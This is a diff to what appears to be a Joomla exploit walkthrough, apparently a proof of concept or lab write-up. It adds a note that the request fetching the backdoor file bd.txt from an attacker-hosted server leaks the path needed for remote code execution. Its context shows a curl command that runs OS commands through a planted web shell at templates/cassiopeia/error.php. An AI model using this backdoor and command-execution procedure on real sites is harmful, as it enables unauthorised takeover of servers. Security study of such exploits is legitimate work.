@@ -33,6 +33,7 @@
     * **NOTES**:
       * `192.168.5.19` - target Joomla site
       * `192.168.5.5` - web server hosting the payload
+      * when fetching backdoor from attacker's web server, the request to `bd.txt` will contain `jformFilename` in the URI query (contains path required for RCE)
 
 5. [post exploit] execute OS command
 
@@ -40,7 +41,7 @@
     curl "http://192.168.5.19/templates/cassiopeia/error.php?pass=test&cmd=id"
     ```
 
-    * **NOTE**: endpoint URL constructed based on exfiltrated data (obtained via `GET` request, when fetching `bd.txt`)
+    * **NOTE**: endpoint URI constructed based on exfiltrated data (obtained in previous step)
 
 6. [restore file] restore file via GUI
 
